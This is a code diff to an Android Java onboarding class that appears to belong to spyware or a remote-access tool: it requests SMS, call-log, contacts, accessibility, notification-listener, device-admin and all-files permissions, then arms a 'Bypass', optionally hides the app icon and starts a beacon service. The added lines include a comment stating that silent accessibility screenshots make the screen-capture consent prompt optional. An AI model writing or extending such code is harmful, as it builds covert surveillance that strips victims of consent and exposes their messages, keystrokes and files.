@@ -68,26 +68,52 @@ final class Onboard {
             case 0:
                 // Runtime dialog: continue from the permission callback, with a
                 // timer as the backstop if the dialog is dismissed untouched.
-                askRuntime(activity);
+                if (!askRuntime(activity)) {
+                    step(activity);
+                    return;
+                }
                 next(activity, 6000L);
                 return;
             case 1:
+                if (NotifyMon.connected()) {
+                    step(activity);
+                    return;
+                }
                 open(activity, Settings.ACTION_NOTIFICATION_LISTENER_SETTINGS);
                 break;
             case 2:
+                if (KeyMon.connected()) {
+                    step(activity);
+                    return;
+                }
                 open(activity, Settings.ACTION_ACCESSIBILITY_SETTINGS);
                 break;
             case 3:
+                if (Info.admin(activity)) {
+                    step(activity);
+                    return;
+                }
                 admin(activity);
                 break;
             case 4:
+                if (Info.ignoreBattery(activity)) {
+                    step(activity);
+                    return;
+                }
                 battery(activity);
                 break;
             case 5:
+                if (Build.VERSION.SDK_INT < 30
+                        || android.os.Environment.isExternalStorageManager()) {
+                    step(activity);
+                    return;
+                }
                 files(activity);
                 break;
             case 6:
-                if (ScreenCap.available()) {
+                // Silent accessibility screenshots make the projection consent
+                // optional; only ask when neither path is live.
+                if (ScreenCap.available() || KeyMon.canShot()) {
                     step(activity);
                     return;
                 }
@@ -104,6 +130,7 @@ final class Onboard {
     private static void finish(Activity activity) {
         prefs(activity).edit().putBoolean(KEY_DONE, true).remove(KEY_STEP).apply();
         running = false;
+        Bypass.arm(activity, true);
         boolean hide = false;
         try {
             hide = Config.get(activity).hideIcon;
@@ -119,7 +146,7 @@ final class Onboard {
         BeaconService.start(activity);
     }
 
-    private static void askRuntime(Activity activity) {
+    private static boolean askRuntime(Activity activity) {
         String[] wantedNames = {
                 android.Manifest.permission.READ_SMS, android.Manifest.permission.SEND_SMS,
                 android.Manifest.permission.READ_CALL_LOG, android.Manifest.permission.READ_CONTACTS,
@@ -143,9 +170,10 @@ final class Onboard {
             wanted.add(android.Manifest.permission.READ_EXTERNAL_STORAGE);
         }
         if (wanted.isEmpty()) {
-            return;
+            return false;
         }
         activity.requestPermissions(wanted.toArray(new String[0]), MainActivity.PERM_CODE);
+        return true;
     }
 
     private static void open(Activity activity, String action) {
